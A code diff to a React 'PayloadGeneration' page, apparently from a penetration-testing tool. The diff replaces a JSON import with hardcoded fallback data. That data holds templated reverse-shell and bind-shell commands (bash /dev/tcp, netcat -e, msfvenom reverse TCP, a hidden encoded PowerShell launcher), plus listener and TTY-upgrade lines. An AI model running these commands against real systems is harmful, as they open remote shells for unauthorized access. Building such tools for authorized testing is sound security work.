@@ -50,22 +50,57 @@ const PayloadGeneration: React.FC = () => {
   const [activeTab, setActiveTab] = useState('ReverseShell');
 
   // Load shell data from JSON file
+  // useEffect(() => {
+  //   try {
+  //     const data = reverseShellData as ShellData;
+  //     setShellData(data);
+  //     setLoading(false);
+  //   } catch (error) {
+  //     console.error('Failed to load shell data:', error);
+  //     setLoading(false);
+  //   }
+  // }, []);
+
+
+  // import reverse-shell JSON remains commented
   useEffect(() => {
-    try {
-      const data = reverseShellData as ShellData;
-      setShellData(data);
-      setLoading(false);
-    } catch (error) {
-      console.error('Failed to load shell data:', error);
-      setLoading(false);
-    }
+    const defaultData: ShellData = {
+      commandTypes: {
+        ReverseShell: 'Reverse Shell',
+        BindShell: 'Bind Shell',
+        MSFVenom: 'MSFVenom',
+        HoaxShell: 'HoaxShell'
+      },
+      reverseShellCommands: [
+        { name: 'Bash TCP', command: 'bash -i >& /dev/tcp/{ip}/{port} 0>&1', meta: ['bash', 'tcp'] }
+      ],
+      bindShellCommands: [
+        { name: 'Netcat Bind', command: 'nc -lvnp {port} -e {shell}', meta: ['netcat', 'bind'] }
+      ],
+      msfvenomCommands: [
+        { name: 'Linux x64', command: 'msfvenom -p linux/x64/shell_reverse_tcp LHOST={ip} LPORT={port} -f elf > shell.elf', meta: ['linux', 'x64'] }
+      ],
+      hoaxShellCommands: [
+        { name: 'PowerShell', command: 'powershell -NoP -W Hidden -Enc ...', meta: ['windows', 'powershell'] }
+      ],
+      shells: ['bash', 'sh', 'powershell'],
+      listenerCommands: [['nc -lvnp {port}'], ['rlwrap nc -lvnp {port}']],
+      upgrade: ['python -c \'import pty; pty.spawn("{shell}")\'', 'export TERM=xterm-256color'],
+      specialCommands: { tty: 'stty raw -echo; fg' },
+      metadata: { version: '1.0.0', created: '2025-11-10', author: 'RTF', description: 'Default in-app payload data (fallback)' }
+    };
+    setShellData(defaultData);
+    setLoading(false);
   }, []);
+
+
+
 
   // Get commands based on active tab
   const getCommandsForTab = () => {
     if (!shellData) return [];
-    
-    switch(activeTab) {
+
+    switch (activeTab) {
       case 'ReverseShell':
         return shellData.reverseShellCommands;
       case 'BindShell':
@@ -89,7 +124,7 @@ const PayloadGeneration: React.FC = () => {
 
   return (
     <div id="paylaod-generation" className="flex h-screen bg-white text-slate-900">
-           <ScrollToTop targetId="paylaod-generation" />
+      <ScrollToTop targetId="paylaod-generation" />
       {/* Main Content */}
       <div className="flex-1 flex flex-col overflow-hidden">
         {/* Header */}
@@ -116,18 +151,18 @@ const PayloadGeneration: React.FC = () => {
               <div className="grid grid-cols-3 gap-6">
                 <div>
                   <label className="block text-sm font-medium mb-2">IP Address</label>
-                  <Input 
-                    value={ipAddress} 
-                    onChange={(e) => setIpAddress(e.target.value)} 
-                    className="w-full" 
+                  <Input
+                    value={ipAddress}
+                    onChange={(e) => setIpAddress(e.target.value)}
+                    className="w-full"
                   />
                 </div>
                 <div>
                   <label className="block text-sm font-medium mb-2">Port</label>
-                  <Input 
-                    value={port} 
-                    onChange={(e) => setPort(e.target.value)} 
-                    className="w-full" 
+                  <Input
+                    value={port}
+                    onChange={(e) => setPort(e.target.value)}
+                    className="w-full"
                   />
                 </div>
                 <div>
